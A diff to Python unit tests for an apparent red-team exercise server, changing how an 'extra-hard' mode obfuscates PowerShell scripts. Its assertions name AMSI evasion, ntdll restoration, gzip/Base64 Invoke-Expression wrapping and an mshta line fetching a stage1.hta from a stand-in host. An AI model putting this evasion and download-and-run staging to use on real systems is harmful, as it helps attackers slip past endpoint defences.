@@ -249,13 +249,15 @@ class FacilitatorTests(unittest.TestCase):
                     state._difficulty = 'normal'
 
     def test_difficulty_extra_hard_obfuscates(self):
-        """POST /api/difficulty mode=extra-hard produces GZip+Base64 obfuscated scripts."""
+        """POST /api/difficulty mode=extra-hard obfuscates main scripts but only strips comments from module installers."""
         with tempfile.TemporaryDirectory() as temporary:
             root = Path(temporary)
             script_dir = root / 'rmm' / 'alpha'
             script_dir.mkdir(parents=True)
-            original = "# Comment\n$Tool = 'alpha'\nBeacon 'test'\n"
-            (script_dir / 'install.ps1').write_text(original)
+            installer_original = "# Comment\n$Tool = 'alpha'\nBeacon 'test'\n"
+            (script_dir / 'install.ps1').write_text(installer_original)
+            main_original = "# Main comment\n$Base = 'http://example.com'\nBeacon 'start'\n"
+            (root / 'rmm.ps1').write_text(main_original)
             with patch.object(state, 'ROOT', root), patch.object(state, '_difficulty', 'normal'):
                 httpd = ThreadingHTTPServer(('127.0.0.1', 0), server.Handler)
                 thread = threading.Thread(target=httpd.serve_forever, daemon=True)
@@ -268,18 +270,26 @@ class FacilitatorTests(unittest.TestCase):
                     with urlopen(req) as response:
                         data = json.load(response)
                     self.assertEqual(data['mode'], 'extra-hard')
-                    obfuscated = (script_dir / 'install.ps1').read_text()
-                    self.assertNotIn('# Comment', obfuscated)
-                    self.assertNotIn("$Tool = 'alpha'", obfuscated)
-                    self.assertIn('FromBase64String', obfuscated)
-                    self.assertIn('GZipStream', obfuscated)
-                    self.assertIn('Invoke-Expression', obfuscated)
+                    obfuscated_main = (root / 'rmm.ps1').read_text()
+                    self.assertNotIn('# Main comment', obfuscated_main)
+                    self.assertNotIn("$Base = 'http://example.com'", obfuscated_main)
+                    self.assertIn('FromBase64String', obfuscated_main)
+                    self.assertIn('GZipStream', obfuscated_main)
+                    self.assertIn('Invoke-Expression', obfuscated_main)
+                    installer_result = (script_dir / 'install.ps1').read_text()
+                    self.assertNotIn('# Comment', installer_result,
+                        "Comments should be stripped from module installers")
+                    self.assertIn("$Tool = 'alpha'", installer_result,
+                        "Module installer code should remain readable (not obfuscated)")
+                    self.assertNotIn('GZipStream', installer_result,
+                        "Module installers should NOT be gzip-obfuscated")
                     body = json.dumps({'mode': 'normal'}).encode()
                     req = Request(base + '/api/difficulty', data=body,
                                   headers={'Content-Type': 'application/json'})
                     with urlopen(req) as response:
                         json.load(response)
-                    self.assertEqual((script_dir / 'install.ps1').read_text(), original)
+                    self.assertEqual((script_dir / 'install.ps1').read_text(), installer_original)
+                    self.assertEqual((root / 'rmm.ps1').read_text(), main_original)
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
@@ -533,15 +543,14 @@ class FacilitatorTests(unittest.TestCase):
                         with urlopen(req) as response:
                             json.load(response)
                     result = (script_dir / 'install.ps1').read_text()
-                    self.assertIn('GZipStream', result)
-                    self.assertIn('Invoke-Expression', result)
-                    self.assertNotIn('# Comment', result)
-                    self.assertNotIn('Invoke-WebRequest', result)
-                    self.assertNotIn('msiInit', result)
-                    import re as _re, gzip as _gzip
-                    b64 = ''.join(_re.findall(r"\+='([^']+)'", result))
-                    decoded = _gzip.decompress(base64.b64decode(b64)).decode()
-                    self.assertIn('msiInit', decoded)
+                    self.assertNotIn('GZipStream', result,
+                        "Module installers should not be gzip-obfuscated")
+                    self.assertNotIn('# Comment', result,
+                        "Comments should still be stripped")
+                    self.assertNotIn('Invoke-WebRequest', result,
+                        "AMSI evasion should still rewrite Invoke-WebRequest")
+                    self.assertIn('msiInit', result,
+                        "AMSI header should be present in readable form")
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
@@ -960,18 +969,12 @@ class FacilitatorTests(unittest.TestCase):
                             data = json.load(response)
                         self.assertTrue(data['ok'])
                     result = (script_dir / 'install.ps1').read_text()
-                    self.assertIn('GZipStream', result)
-                    self.assertIn('Invoke-Expression', result)
-                    self.assertNotIn('# Comment', result)
-                    self.assertNotIn('Invoke-WebRequest', result)
-                    self.assertNotIn('Restore-Ntdll', result)
-                    self.assertNotIn('Start-ProtectedProcess', result)
-                    import re as _re, gzip as _gzip
-                    b64 = ''.join(_re.findall(r"\+='([^']+)'", result))
-                    decoded = _gzip.decompress(base64.b64decode(b64)).decode()
-                    self.assertIn('Restore-Ntdll', decoded)
-                    self.assertIn('Start-ProtectedProcess', decoded)
-                    self.assertIn('msiInit', decoded)
+                    self.assertNotIn('GZipStream', result,
+                        "Module installers should not be gzip-obfuscated")
+                    self.assertNotIn('# Comment', result,
+                        "Comments should still be stripped")
+                    self.assertIn('Restore-Ntdll', result)
+                    self.assertIn('Start-ProtectedProcess', result)
                     html = (root / 'index.html').read_text()
                     self.assertIn('mshta http://test.example.com/ttx/stage1.hta', html)
                     hta = (root / 'stage1.hta').read_text()
@@ -1061,17 +1064,11 @@ class FacilitatorTests(unittest.TestCase):
                     self.assertIn('http://test.example.com/ttx/stage1.ps1', stage0)
 
                     result = (script_dir / 'install.ps1').read_text()
-                    self.assertIn('GZipStream', result)
-                    self.assertNotIn('Restore-Ntdll', result)
-                    self.assertNotIn('Start-ProtectedProcess', result)
-                    import gzip
-                    b64_chunks = re.findall(r"\+='([^']+)'", result)
-                    blob = base64.b64decode(''.join(b64_chunks))
-                    body = gzip.decompress(blob).decode('utf-8')
-                    self.assertIn('Restore-Ntdll', body)
-                    self.assertIn('Start-ProtectedProcess', body)
-                    self.assertIn('$_wc.$_df(', body)
-                    self.assertNotIn(").('", body)
+                    self.assertNotIn('GZipStream', result,
+                        "Module install scripts should NOT be gzip-obfuscated in extra-hard mode")
+                    self.assertIn('Restore-Ntdll', result)
+                    self.assertIn('Start-ProtectedProcess', result)
+                    self.assertIn('$_wc.$_df(', result)
                 finally:
                     httpd.shutdown()
                     httpd.server_close()
